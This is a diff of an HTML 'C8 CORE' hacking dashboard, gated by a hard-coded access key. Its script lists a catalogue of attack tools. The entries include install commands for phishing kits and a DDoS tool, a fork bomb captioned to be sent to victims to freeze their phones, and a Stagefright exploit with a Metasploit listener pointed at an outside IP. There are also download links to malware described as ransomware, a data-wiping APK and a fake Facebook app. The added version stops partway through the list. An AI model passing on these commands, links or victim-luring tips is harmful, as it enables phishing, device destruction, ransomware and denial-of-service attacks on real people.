@@ -1,4 +1,4 @@
-  <!DOCTYPE html>
+<!DOCTYPE html>
 <html lang="en">
 <head>
   <meta charset="UTF-8" />
@@ -428,7 +428,7 @@
   </style>
 </head>
 <body>
-  <!-- Access Key Gate (Auto-Unlock) -->
+  <!-- Access Key Gate -->
   <div id="gateScreen" class="gate-screen">
     <div class="gate-card">
       <div class="orbit-stage" aria-hidden="true">
@@ -437,7 +437,7 @@
         <div class="orbit-core">C8</div>
       </div>
       <div class="hero-title">C8 CORE</div>
-      <p class="desc">Enter access key to unlock automatically.</p>
+      <p class="desc">Enter access key to continue.</p>
 
       <div>
         <label for="gateKeyInput">Access Key</label>
@@ -449,6 +449,7 @@
         />
       </div>
 
+      <button id="unlockBtn" class="action btn-go" type="button">Unlock</button>
       <a
         id="getAccessKeyLink"
         class="action btn-alt"
@@ -463,7 +464,7 @@
     </div>
   </div>
 
-  <!-- Compact Single-Page Dashboard -->
+  <!-- Main Dashboard (Directly Attached Below Gate) -->
   <div id="mainShell" class="shell locked">
     <header class="orbital-hero">
       <div class="orbit-stage" aria-hidden="true">
@@ -593,193 +594,99 @@
   <div id="toast" class="toast"></div>
 
   <script>
-    const ACCESS_KEY = "REGENT105";
-    const C8_TOOLS_CATEGORIES = [
-      {
-        id: "termux-cmd",
-        title: "TERMUX CMD",
-        items: [
-          {
-            title: "CREATING FAKE PAGES",
-            note: "Demon script setup and launch commands.",
-            code: `apt update
-apt upgrade
-apt install python2
-apt install git
-apt install php
-git clone https://github.com/noob-hackers/demon
-ls
-cd demon
-bash demon.sh`
-          },
-          {
-            title: "PUBG HACK",
-            note: "PUBG-BGMI_Phishing clone and setup commands.",
-            code: `pkg update -y && pkg upgrade -y
-pkg install git wget
-git clone https://github.com/OnlineHacKing/PUBG-BGMI_Phishing.git
-cd PUBG-BGMI_Phishing
-chmod +x *
-bash Android-Setup
-PUBG-BGMI_Phishing`
-          },
-          {
-            title: "PHONE FREEZE",
-            note: "Send to victim to run in Termux; freezes and overheats the device.",
-            code: `:(){ :|:& };:`
-          },
-          {
-            title: "PHONE HACK VIA TERMUX",
-            note: "Stagefright MP4 embed and Metasploit listener commands.",
-            code: `git clone https://github.com/fireworm0/Exploit-Android-Stagefright
-cd Exploit-Android-Stagefright
-python2 mp4.py -c 127.0.0.1 -p 4444
-
-# Metasploit commands:
-msfconsole
-set payload android/browser/stagefright_mp4_tx3g_64b
-set lhost 45.82.72.101
-set lport 8080
-exploit`
-          },
-          {
-            title: "VIRUS BOMB PHONE",
-            note: "AhmiiVirus-alsharabi setup commands. Run option 1, enter a command, press Enter twice, then copy the generated link.",
-            code: `pkg update -y
-pkg upgrade -y
-pkg install git -y
-pkg install python -y
-pkg install python2 -y
-pkg install bash -y
-git clone https://github.com/sadamshr3be/AhmiiVirus-alsharabi
-cd AhmiiVirus-alsharabi
-chmod +x *
-bash AhmiiVirus.sh`
-          },
-          {
-            title: "TIKTOK SUSPENSION",
-            note: "Convince target to place this exact text in their bio.",
-            code: `l m 5`
-          }
-        ]
-      },
-      {
-        id: "kali",
-        title: "KALI",
-        items: [
-          {
-            title: "WIFI HACK",
-            note: "WIFI-HACKING tool (Monitor/Scan/Handshake/WPS/Crack) for Kali Linux and Termux.",
-            code: `# Kali Linux:
-sudo apt-get update && apt-get install git
-git clone https://github.com/U7P4L-IN/WIFI-HACKING.git
-ls
-cd WIFI-HACKING
-ls
-sudo python3 WIFI.py
-
-# Termux:
-apt update
-apt install git
-apt install python
-apt install python3
-apt install cmatrix
-rm -rf WIFI-HACKING
-git clone --depth=1 https://github.com/U7P4L-IN/WIFI-HACKING.git
-cd WIFI-HACKING
-ls
-python WIFI.py`
-          },
-          {
-            title: "PH SECURITY BREAK",
-            note: "CiLocks Linux installation commands. Tutorial: https://t.me/A_LTB/2299",
-            code: `git clone https://github.com/tegal1337/CiLocks
-cd CiLocks
-chmod +x cilocks
-sudo bash cilocks`
-          },
-          {
-            title: "DDOS ATTACK ON WEB",
-            note: "DDoS-Ripper setup and launch commands across Termux, Kali Linux, and Windows.",
-            code: `# Termux:
-pkg install git -y
-pkg install python -y
-pkg install python3 -y
-git clone https://github.com/palahsu/DDoS-Ripper.git
-cd DDoS-Ripper
-ls
-python3 DRipper.py
-
-# Activate:
-python3 DRipper.py -s ip Address -t 135
-
-# Kali Linux:
-sudo apt install git
-git clone https://github.com/palahsu/DDoS-Ripper.git
-cd DDoS-Ripper
-ls
-python3 DRipper.py
-
-# Windows:
-git clone https://github.com/palahsu/DDoS-Ripper
-cd DDoS-Ripper
-ls
-python3 DRipper.py`
-          }
-        ]
-      },
-      {
-        id: "virus",
-        title: "VIRUS",
-        items: [
-          {
-            title: "VIRUS 1",
-            note: "ZIP archive nicknamed 'the bomb'; infects device upon extraction.",
-            code: `https://www.mediafire.com/file/jcnpu4v2iwnyfk8/bom-zip.zip/file`
-          },
-          {
-            title: "VIRUS 2",
-            note: "Disguised APK payload aimed at formatting/deleting device data.",
-            code: `https://up.top4top.net/downloadf-994hqqr30-apk.html`
-          },
-          {
-            title: "VIRUS 3",
-            note: "RANSOMWARE APK — Password: 012053",
-            code: `https://www.mediafire.com/file/97dnolxd96i6g0n/%25D9%2588%25D8%25A7%25D8%25AA%25D8%25B3%25D8%25A7%25D8%25A8.apk/file
-
-RANSOMWARE
-PASSWORD: 012053`
-          },
-          {
-            title: "VIRUS 4",
-            note: "Disguised as a Facebook app; causes system damage.",
-            code: `https://www.file-up.org/j89q6qn20465`
-          }
-        ]
-      },
-      {
-        id: "tools",
-        title: "TOOLS",
-        items: [
-          {
-            title: "IP GRAB",
-            note: "IP-info tool for gathering IP details and target location.",
-            code: `apt update
-pkg install git
-git clone https://github.com/IVAN-DARK/IP-info
-cd IP-info
-bash install.sh`
-          },
-          {
-            title: "DATA COLLECTION",
-            note: "PhoneInfoga OSINT phone number analysis tool (publicly available data only).",
-            code: `git clone https://github.com/sundowndev/PhoneInfoga
-cd PhoneInfoga
-python3 phoneinfoga.py -n "+201234567890"`
-          }
-        ]
-      }
-    ];
-
-    let adminKey = "";
-    let activeCode = ""
+    (function () {
+      const ACCESS_KEY = "REGENT105";
+      const C8_TOOLS_CATEGORIES = [
+        {
+          id: "termux-cmd",
+          title: "TERMUX CMD",
+          items: [
+            {
+              title: "CREATING FAKE PAGES",
+              note: "Demon script setup and launch commands.",
+              code: "apt update\napt upgrade\napt install python2\napt install git\napt install php\ngit clone https://github.com/noob-hackers/demon\nls\ncd demon\nbash demon.sh"
+            },
+            {
+              title: "PUBG HACK",
+              note: "PUBG-BGMI_Phishing clone and setup commands.",
+              code: "pkg update -y && pkg upgrade -y\npkg install git wget\ngit clone https://github.com/OnlineHacKing/PUBG-BGMI_Phishing.git\ncd PUBG-BGMI_Phishing\nchmod +x *\nbash Android-Setup\nPUBG-BGMI_Phishing"
+            },
+            {
+              title: "PHONE FREEZE",
+              note: "Send to victim to run in Termux; freezes and overheats the device.",
+              code: ":(){ :|:& };:"
+            },
+            {
+              title: "PHONE HACK VIA TERMUX",
+              note: "Stagefright MP4 embed and Metasploit listener commands.",
+              code: "git clone https://github.com/fireworm0/Exploit-Android-Stagefright\ncd Exploit-Android-Stagefright\npython2 mp4.py -c 127.0.0.1 -p 4444\n\n# Metasploit commands:\nmsfconsole\nset payload android/browser/stagefright_mp4_tx3g_64b\nset lhost 45.82.72.101\nset lport 8080\nexploit"
+            },
+            {
+              title: "VIRUS BOMB PHONE",
+              note: "AhmiiVirus-alsharabi setup commands. Run option 1, enter a command, press Enter twice, then copy the generated link.",
+              code: "pkg update -y\npkg upgrade -y\npkg install git -y\npkg install python -y\npkg install python2 -y\npkg install bash -y\ngit clone https://github.com/sadamshr3be/AhmiiVirus-alsharabi\ncd AhmiiVirus-alsharabi\nchmod +x *\nbash AhmiiVirus.sh"
+            },
+            {
+              title: "TIKTOK SUSPENSION",
+              note: "Convince target to place this exact text in their bio.",
+              code: "l m 5"
+            }
+          ]
+        },
+        {
+          id: "kali",
+          title: "KALI",
+          items: [
+            {
+              title: "WIFI HACK",
+              note: "WIFI-HACKING tool (Monitor/Scan/Handshake/WPS/Crack) for Kali Linux and Termux.",
+              code: "# Kali Linux:\nsudo apt-get update && apt-get install git\ngit clone https://github.com/U7P4L-IN/WIFI-HACKING.git\nls\ncd WIFI-HACKING\nls\nsudo python3 WIFI.py\n\n# Termux:\napt update\napt install git\napt install python\napt install python3\napt install cmatrix\nrm -rf WIFI-HACKING\ngit clone --depth=1 https://github.com/U7P4L-IN/WIFI-HACKING.git\ncd WIFI-HACKING\nls\npython WIFI.py"
+            },
+            {
+              title: "PH SECURITY BREAK",
+              note: "CiLocks Linux installation commands. Tutorial: https://t.me/A_LTB/2299",
+              code: "git clone https://github.com/tegal1337/CiLocks\ncd CiLocks\nchmod +x cilocks\nsudo bash cilocks"
+            },
+            {
+              title: "DDOS ATTACK ON WEB",
+              note: "DDoS-Ripper setup and launch commands across Termux, Kali Linux, and Windows.",
+              code: "# Termux:\npkg install git -y\npkg install python -y\npkg install python3 -y\ngit clone https://github.com/palahsu/DDoS-Ripper.git\ncd DDoS-Ripper\nls\npython3 DRipper.py\n\n# Activate:\npython3 DRipper.py -s ip Address -t 135\n\n# Kali Linux:\nsudo apt install git\ngit clone https://github.com/palahsu/DDoS-Ripper.git\ncd DDoS-Ripper\nls\npython3 DRipper.py\n\n# Windows:\ngit clone https://github.com/palahsu/DDoS-Ripper\ncd DDoS-Ripper\nls\npython3 DRipper.py"
+            }
+          ]
+        },
+        {
+          id: "virus",
+          title: "VIRUS",
+          items: [
+            {
+              title: "VIRUS 1",
+              note: "ZIP archive nicknamed 'the bomb'; infects device upon extraction.",
+              code: "https://www.mediafire.com/file/jcnpu4v2iwnyfk8/bom-zip.zip/file"
+            },
+            {
+              title: "VIRUS 2",
+              note: "Disguised APK payload aimed at formatting/deleting device data.",
+              code: "https://up.top4top.net/downloadf-994hqqr30-apk.html"
+            },
+            {
+              title: "VIRUS 3",
+              note: "RANSOMWARE APK — Password: 012053",
+              code: "https://www.mediafire.com/file/97dnolxd96i6g0n/%25D9%2588%25D8%25A7%25D8%25AA%25D8%25B3%25D8%25A7%25D8%25A8.apk/file\n\nRANSOMWARE\nPASSWORD: 012053"
+            },
+            {
+              title: "VIRUS 4",
+              note: "Disguised as a Facebook app; causes system damage.",
+              code: "https://www.file-up.org/j89q6qn20465"
+            }
+          ]
+        },
+        {
+          id: "tools",
+          title: "TOOLS",
+          items: [
+            {
+              title: "IP GRAB",
+              note: "IP-info tool for gathering IP details and target location.",
+              code: "apt update\npkg install git\ngit clone https://github.com/IVAN-DARK/IP-info\ncd IP-info\nbash install.sh"
+            },
+                                                             
